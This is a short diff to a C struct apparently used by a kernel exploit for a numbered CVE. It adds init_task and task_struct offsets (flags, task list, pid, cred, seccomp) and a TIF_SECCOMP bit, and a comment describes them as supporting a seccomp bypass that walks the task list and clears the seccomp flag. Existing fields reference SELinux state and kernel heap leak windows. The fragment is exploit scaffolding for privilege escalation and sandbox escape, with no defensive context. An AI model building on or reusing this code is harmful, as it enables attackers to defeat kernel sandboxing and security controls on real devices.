@@ -44,6 +44,15 @@ struct cve143204_profile {
     unsigned long long sym_selinux_state;
     unsigned long long sym_module_notify_list;
     unsigned long long sym_tracepoint_sys_exit;
+    unsigned long long sym_init_task;
+
+    /* App-context seccomp bypass (task list walk + TIF_SECCOMP clear). */
+    unsigned int task_flags_off;
+    unsigned int task_tasks_off;
+    unsigned int task_pid_off;
+    unsigned int task_cred_off;
+    unsigned int task_seccomp_off;
+    unsigned int tif_seccomp_bit;
 
     /* Kernel heap pointer window used by leak fingerprints. */
     unsigned long long heap_va_min;
